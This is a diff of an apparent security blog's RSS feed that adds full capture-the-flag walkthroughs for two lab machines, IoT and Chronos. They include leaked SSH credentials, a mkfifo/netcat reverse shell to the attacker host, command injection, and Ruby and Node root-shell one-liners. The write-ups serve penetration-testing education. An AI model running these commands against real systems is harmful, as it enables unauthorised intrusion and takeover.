-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.30&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through leaked MQTT credentials, and escalate privileges through Linux capabilities.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/iot/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.30 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE                  REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh                      syn-ack OpenSSH 10.0p2 Debian 7+deb13u2 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;1883/tcp open  mosquitto                syn-ack Mosquitto version 2.0.21
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| mqtt-subscribe:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   Topics and their most recent payloads:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     $SYS/broker/load/bytes/received/15min: 4.57
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     $SYS/broker/clients/maximum: 9
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     ssh/login: redteam:Pentest123!
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed two exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the IoT machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.30</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through leaked MQTT credentials, and escalate privileges through Linux capabilities.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/iot/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.30 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE                  REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh                      syn-ack OpenSSH 10.0p2 Debian 7+deb13u2 (protocol 2.0)
+</span></span><span style="display:flex;"><span>1883/tcp open  mosquitto                syn-ack Mosquitto version 2.0.21
+</span></span><span style="display:flex;"><span>| mqtt-subscribe:
+</span></span><span style="display:flex;"><span>|   Topics and their most recent payloads:
+</span></span><span style="display:flex;"><span>|     $SYS/broker/load/bytes/received/15min: 4.57
+</span></span><span style="display:flex;"><span>|     $SYS/broker/clients/maximum: 9
+</span></span><span style="display:flex;"><span>|     ssh/login: redteam:Pentest123!
+</span></span></code></pre></div><p>The scan revealed two exposed services:</p>
+<ul>
+<li>SSH running on port <code>22</code></li>
+<li>MQTT broker running on port <code>1883</code></li>
+</ul>
+<p>The MQTT service was the most interesting target because Nmap enumeration revealed available broker information.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="mqtt---mosquitto">MQTT - Mosquitto</h3>
+<p>The MQTT broker was running on port <code>1883</code>.</p>
+<p>Nmap&rsquo;s MQTT script revealed several broker details, including retained messages and active topics.</p>
+<p>Important output:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>ssh/login: redteam:Pentest123!
+</span></span></code></pre></div><p>The MQTT broker exposed SSH credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: redteam
+</span></span><span style="display:flex;"><span>Password: Pentest123!
+</span></span></code></pre></div><p>These credentials could potentially be used for SSH access.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: redteam
+</span></span><span style="display:flex;"><span>Password: Pentest123!
+</span></span></code></pre></div><p>SSH access was successful.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh redteam@10.10.10.30
+</span></span></code></pre></div><p><img alt="SSH login" loading="lazy" src="/images/hmv/iot/ssh.png"></p>
+<p>Successfully logged into the machine as <code>redteam</code>.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="redteam--root">redteam → root</h3>
+<p>After gaining access, I started local enumeration.</p>
+<p>The first check was sudo permissions:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/iot/sudo_perm.png"></p>
+<p>The user did not have any sudo privileges.</p>
+<p>You can replace that section with this corrected wording:</p>
+<p>I also checked whether <code>doas</code> was installed on the machine:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>which doas
+</span></span></code></pre></div><p><img alt="doas permissions" loading="lazy" src="/images/hmv/iot/doas.png"></p>
+<p>The <code>doas</code> binary was not available on the system, so there was no <code>doas</code> configuration to abuse.</p>
+<hr>
+<h3 id="checking-user-information">Checking User Information</h3>
+<p>I checked the user&rsquo;s groups:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>groups
+</span></span></code></pre></div><p>No useful group memberships were found.</p>
+<p>The home directory did not contain any useful information, and the bash history was empty.</p>
+<p><img alt="Bash history" loading="lazy" src="/images/hmv/iot/bash_hist.png"></p>
+<hr>
+<h3 id="linux-capabilities-abuse">Linux Capabilities Abuse</h3>
+<p>Since sudo and other common escalation methods were unavailable, I checked for binaries with special capabilities.</p>
+<p>Command used:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getcap -r / 2&gt;/dev/null
+</span></span></code></pre></div><p>A vulnerable capability was discovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/ruby3.3 cap_setuid+ep
+</span></span></code></pre></div><p>The Ruby binary had the <code>cap_setuid</code> capability, allowing it to change its UID to <code>0</code> (root).</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://gtfobins.org/gtfobins/ruby/#shell">https://gtfobins.org/gtfobins/ruby/#shell</a></li>
+</ul>
+<p>Using the GTFOBins Ruby capability abuse technique:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ruby" data-lang="ruby"><span style="display:flex;"><span>ruby <span style="color:#f92672">-</span>e <span style="color:#e6db74">&#39;Process::Sys.setuid(0); exec &#34;/bin/sh&#34;&#39;</span>
+</span></span></code></pre></div><p>The command successfully spawned a root shell.</p>
+<p><img alt="Capability abuse" loading="lazy" src="/images/hmv/iot/cap_root.png"></p>
+<p>Root access was obtained.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>redteam:Pentest123!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:4a8e67f8bb252d0b4feab103b8d58f553644f39d33314beff8b9214879451de1
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:cb0f023463e47a76f9d69e0b435a10882b6dd7489c5ca4d4b6ccac9c631a46d8
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Chronos - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnhub/chronos/</link>
       <pubDate>Sun, 19 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnhub/chronos/</guid>
-      
-      <description>&lt;h2 id=&#34;chronos---walkthrough&#34;&gt;Chronos - Walkthrough&lt;/h2&gt;
-&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.151.249.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.151.249.111&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a &lt;strong&gt;command injection vulnerability&lt;/strong&gt;, and escalate privileges by exploiting a vulnerable &lt;strong&gt;express-fileupload&lt;/strong&gt; application running on an internal service.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/vulnhub/chronos/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:80
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:8000
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;To gather additional information, I performed a full Nmap scan.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;sudo nmap -sSCV -A -p22,80,3306,8080 -oN nmap/ports 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;nmap-output&#34;&gt;Nmap Output&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Starting Nmap 7.99 ( https://nmap.org ) at 2026-05-26 00:07 +0200
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Nmap scan report for 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Host is up (0.00030s latency).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE  SERVICE    VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open   ssh        OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open   http       Apache httpd 2.4.29 ((Ubuntu))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3306/tcp closed mysql
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;8080/tcp closed http-proxy
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and Apache were publicly accessible, so web enumeration became the next step.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Chronos machine.</description>
+      <content:encoded><![CDATA[<h2 id="chronos---walkthrough">Chronos - Walkthrough</h2>
+<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.151.249.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.151.249.111</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a <strong>command injection vulnerability</strong>, and escalate privileges by exploiting a vulnerable <strong>express-fileupload</strong> application running on an internal service.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/vulnhub/chronos/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.151.249.111
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.151.249.111:22
+</span></span><span style="display:flex;"><span>Open 10.151.249.111:80
+</span></span><span style="display:flex;"><span>Open 10.151.249.111:8000
+</span></span></code></pre></div><p>To gather additional information, I performed a full Nmap scan.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -sSCV -A -p22,80,3306,8080 -oN nmap/ports 10.151.249.111
+</span></span></code></pre></div><h3 id="nmap-output">Nmap Output</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Starting Nmap 7.99 ( https://nmap.org ) at 2026-05-26 00:07 +0200
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Nmap scan report for 10.151.249.111
+</span></span><span style="display:flex;"><span>Host is up (0.00030s latency).
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT     STATE  SERVICE    VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open   ssh        OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
+</span></span><span style="display:flex;"><span>80/tcp   open   http       Apache httpd 2.4.29 ((Ubuntu))
+</span></span><span style="display:flex;"><span>3306/tcp closed mysql
+</span></span><span style="display:flex;"><span>8080/tcp closed http-proxy
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux
+</span></span></code></pre></div><p>Only SSH and Apache were publicly accessible, so web enumeration became the next step.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="apache-web-server">Apache Web Server</h2>
+<p>Browsing to the web server initially displayed a simple page showing only the text <strong>&ldquo;Chronos&rdquo;</strong> in a custom font.</p>
+<p><img alt="Http" loading="lazy" src="/images/vulnhub/chronos/http.png"></p>
+<p>Viewing the page source revealed an interesting virtual host:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>chrono.local
+</span></span></code></pre></div><p>After adding the hostname to my <code>/etc/hosts</code> file, the website changed and loaded the actual application. This page displayed the current date and time.</p>
+<p>Inspecting the browser&rsquo;s <strong>Developer Tools</strong> showed that the application retrieved the time using the following endpoint:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/date?format=base58
+</span></span></code></pre></div><p>The <code>format</code> parameter immediately stood out because its value appeared to be passed directly to the backend without proper validation, making it a good candidate for command injection testing.</p>
+<hr>
+<h2 id="command-injection">Command Injection</h2>
+<p>To verify my suspicion, I began testing the <code>format</code> parameter with simple command injection payloads. The application executed the supplied commands, confirming the vulnerability.</p>
+<p>After confirming code execution, I attempted to obtain a reverse shell. A standard Netcat payload failed, likely because the target&rsquo;s version of <code>nc</code> did not support the required options.</p>
+<p>I then switched to the classic <code>mkfifo</code> reverse shell payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2&gt;&amp;<span style="color:#ae81ff">1</span> | nc 10.151.249.142 <span style="color:#ae81ff">9001</span> &gt;/tmp/f
+</span></span></code></pre></div><p>This payload successfully connected back to my listener and provided a shell as the <code>www-data</code> user.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--imera">www-data → imera</h3>
+<p>Checking sudo permissions showed that <code>www-data</code> had no useful privileges.</p>
+<p>While enumerating the system, I noticed a service listening only on localhost.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>127.0.0.1:8080
+</span></span></code></pre></div><p>I forwarded the port to my attacking machine using <code>socat</code>.</p>
+<p><img alt="Port Forwarding" loading="lazy" src="/images/vulnhub/chronos/socat.png"></p>
+<p>After opening the forwarded port in the browser, the page simply displayed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Coming Soon...
+</span></span></code></pre></div><p><img alt="Coming Soon" loading="lazy" src="/images/vulnhub/chronos/co_soon.png"></p>
+<p>Searching the filesystem for this string quickly located the application&rsquo;s source code.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>grep -R <span style="color:#e6db74">&#34;Coming Soon&#34;</span> /opt
+</span></span></code></pre></div><p><img alt="Searching /opt" loading="lazy" src="/images/vulnhub/chronos/opt.png"></p>
+<p>The search pointed to an <code>index.js</code> file.</p>
+<p>Inspecting it revealed the application was using the vulnerable <strong>express-fileupload</strong> package.</p>
+<p><img alt="Application Source" loading="lazy" src="/images/vulnhub/chronos/serv_js.png"></p>
+<p>Searching for public exploits led to a known exploit for this vulnerable version.</p>
+<p><img alt="Exploit Reference" loading="lazy" src="/images/vulnhub/chronos/exp_git.png"></p>
+<p>Executing the exploit successfully provided a shell as <strong>imera</strong>.</p>
+<p><img alt="Shell as imera" loading="lazy" src="/images/vulnhub/chronos/rev_imera.png"></p>
+<hr>
+<h3 id="stabilizing-the-shell">Stabilizing the Shell</h3>
+<p>To obtain a fully interactive shell, I upgraded the TTY.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python3 -c <span style="color:#e6db74">&#34;import pty; pty.spawn(&#39;/bin/bash&#39;)&#34;</span>
+</span></span></code></pre></div><p>After backgrounding the shell:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>stty raw -echo; fg
+</span></span><span style="display:flex;"><span>export TERM<span style="color:#f92672">=</span>xterm
+</span></span></code></pre></div><p>To maintain persistent access, I added my public SSH key.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mkdir ~/.ssh
+</span></span><span style="display:flex;"><span>vi ~/.ssh/authorized_keys
+</span></span></code></pre></div><p>I was then able to connect directly through SSH.</p>
+<p><img alt="SSH as imera" loading="lazy" src="/images/vulnhub/chronos/ssh_imera.png"></p>
+<hr>
+<h3 id="imera--root">imera → root</h3>
+<p>After obtaining access as <code>imera</code>, I checked the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>imera</code> could execute both <code>node</code> and <code>npm</code> as <strong>root</strong> without requiring a password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>(ALL) NOPASSWD: /usr/local/bin/npm *
+</span></span><span style="display:flex;"><span>(ALL) NOPASSWD: /usr/local/bin/node *
+</span></span></code></pre></div><p>Since <code>node</code> can execute arbitrary JavaScript code, this effectively allows arbitrary command execution as the root user.</p>
+<p>A root shell can be spawned directly using Node&rsquo;s <code>child_process</code> module:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /usr/local/bin/node -e <span style="color:#e6db74">&#39;require(&#34;child_process&#34;).spawn(&#34;/bin/sh&#34;,{stdio:[0,1,2]})&#39;</span>
+</span></span></code></pre></div><p><img alt="Sudo Permissions" loading="lazy" src="/images/vulnhub/chronos/sudo_perm_imera.png"></p>
+<p>Executing the command immediately spawned a root shell, completing the privilege escalation.</p>
+<hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>byBjaHJvbm9zIHBlcm5hZWkgZmlsZSBtb3UK
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Decoded:
+</span></span><span style="display:flex;"><span>o chronos pernaei file mou
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>YXBvcHNlIHNpb3BpIG1hemV1b3VtZSBvbmVpcmEK
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Decoded:
+</span></span><span style="display:flex;"><span>apopse siopi mazeuoume oneira
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
